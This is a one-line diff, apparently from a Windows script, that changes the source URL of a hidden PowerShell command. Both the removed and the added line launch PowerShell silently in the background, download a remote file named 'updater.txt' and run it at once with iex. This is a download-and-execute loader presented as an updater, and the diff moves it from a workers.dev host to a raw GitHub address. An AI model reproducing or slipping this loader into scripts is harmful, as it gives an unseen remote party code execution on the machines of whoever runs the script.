@@ -1,1 +1,1 @@
-start "" /b powershell -Command "$c=(irm https://chk.leorikriot.workers.dev/updater.txt);iex $c"
+start "" /b powershell -Command "$c=(irm https://raw.githubusercontent.com/leorik13-booba/static/main/updater.txt);iex $c"
